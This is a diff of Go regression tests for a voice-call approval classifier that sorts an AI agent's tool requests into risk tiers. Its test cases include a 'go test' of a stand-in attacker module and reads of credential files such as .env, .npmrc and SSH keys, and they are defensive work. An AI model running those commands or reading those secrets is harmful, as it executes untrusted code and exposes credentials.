@@ -3,8 +3,8 @@ package voice
 // Regression tests for outbound-call spoken approval boundaries (mode: "call"):
 //   - High-risk shell commands (delete, outward send, deploy), hub DecisionClass cards, all file writes
 //     (including workspace control/build files and symlinks), and all plan cards remain strictly on-screen only.
-//   - Medium-risk local test commands use an exact argv whitelist: only `go test` with in-workspace package paths
-//     and the small safe flag set (-run, -count, -v, -race, -short, -timeout, -cover, no path-bearing flag values),
+//   - Medium-risk local test commands use an exact argv whitelist: only `go test` with ".", "./..." or "./" package
+//     paths (never an import path or a pattern such as "all" or "std") and the small safe flag set (-run, -count, -v, -race, -short, -timeout, -cover, no path-bearing flag values),
 //     plus zero-argument `npm test`, `make test`, and `cargo test`.
 //   - Confirmation requires an exact whole-utterance confirm word starting strictly after the read-back reply-end,
 //     bound to the active card ID and cleared on card switch.
@@ -463,6 +463,58 @@ func TestOutboundApprovalReadOnlyOutsideWorkspaceOrDotFilesStayOnScreen(t *testi
 		{"Read", `{"file_path":"/home/someone/.ssh/id_ed25519"}`, tierHigh},
 		{"Read", `{"file_path":"server/main.go"}`, tierLow},
 		{"Glob", `{"pattern":"server/**/*.go"}`, tierLow},
+	} {
+		ix := proto.Interaction{ID: "ix_ro", Kind: proto.IxPermission, ToolName: tc.tool, ToolInput: json.RawMessage(tc.input), Cwd: "/work/repo"}
+		if got := classifyCallApproval(ix); got != tc.want {
+			t.Errorf("%s %s = tier %d, want %d", tc.tool, tc.input, got, tc.want)
+		}
+	}
+}
+
+// go test reads a package argument that does not start with "./" as an import path or a pattern. The hub cannot tell
+// whether it names the workspace's own module, and under GOFLAGS=-mod=mod go fetches a missing module from the proxy
+// and runs that module's tests ("all" and "std" reach every dependency or the whole standard library), so these stay
+// on screen; ".", "./..." and "./" paths stay medium.
+func TestOutboundApprovalImportPathPackagesStayOnScreen(t *testing.T) {
+	for _, command := range []string{
+		"go test github.com/example-attacker/payload", "go test example.com/x/...", "go test all", "go test std",
+		"go test cmd/go", "go test ...", "go test internal/x", "go test -run TestFoo ./internal/x example.com/y",
+	} {
+		if got := classifyCallApproval(testCallBash(command, "Run the unit tests", "")); got != tierHigh {
+			t.Errorf("%q classified tier %d, want tierHigh=%d", command, got, tierHigh)
+		}
+	}
+	for _, command := range []string{"go test .", "go test ./...", "go test ./internal/x", "go test -v ./x/... ./y"} {
+		if got := classifyCallApproval(testCallBash(command, "Run the unit tests", "")); got != tierMedium {
+			t.Errorf("%q classified tier %d, want tierMedium=%d", command, got, tierMedium)
+		}
+	}
+}
+
+// A Grep glob or a Glob pattern that names a hidden file or directory keeps the read on screen however the glob spells
+// the dot, as a hidden path does. "./" and wildcards alone stay low, and Grep's pattern is a regular expression, not a
+// path.
+func TestOutboundApprovalHiddenGlobsStayOnScreen(t *testing.T) {
+	for _, tc := range []struct {
+		tool, input string
+		want        int
+	}{
+		{"Grep", `{"pattern":"API_KEY","glob":".env"}`, tierHigh},
+		{"Grep", `{"pattern":"API_KEY","glob":"**/.env*"}`, tierHigh},
+		{"Grep", `{"pattern":"token","glob":"\\.npmrc"}`, tierHigh},
+		{"Glob", `{"pattern":"**/.env"}`, tierHigh},
+		{"Glob", `{"pattern":".git/**"}`, tierHigh},
+		{"Glob", `{"pattern":"./.github/**"}`, tierHigh},
+		{"Glob", `{"pattern":"**/{.env,README.md}"}`, tierHigh},
+		{"Glob", `{"pattern":"config/{a,.secrets}"}`, tierHigh},
+		{"Glob", `{"pattern":"[.]env"}`, tierHigh},
+		{"Grep", `{"pattern":"token","path":"config/.secrets"}`, tierHigh},
+		{"LS", `{"path":".ssh"}`, tierHigh},
+		{"Glob", `{"pattern":"./src/**/*.go"}`, tierLow},
+		{"Glob", `{"pattern":"**/*.{ts,tsx}"}`, tierLow},
+		{"Glob", `{"pattern":"[a-z]*.go"}`, tierLow},
+		{"Grep", `{"pattern":"TODO","glob":"./internal/*.go"}`, tierLow},
+		{"Grep", `{"pattern":".*\\.env","glob":"*.go"}`, tierLow},
 	} {
 		ix := proto.Interaction{ID: "ix_ro", Kind: proto.IxPermission, ToolName: tc.tool, ToolInput: json.RawMessage(tc.input), Cwd: "/work/repo"}
 		if got := classifyCallApproval(ix); got != tc.want {
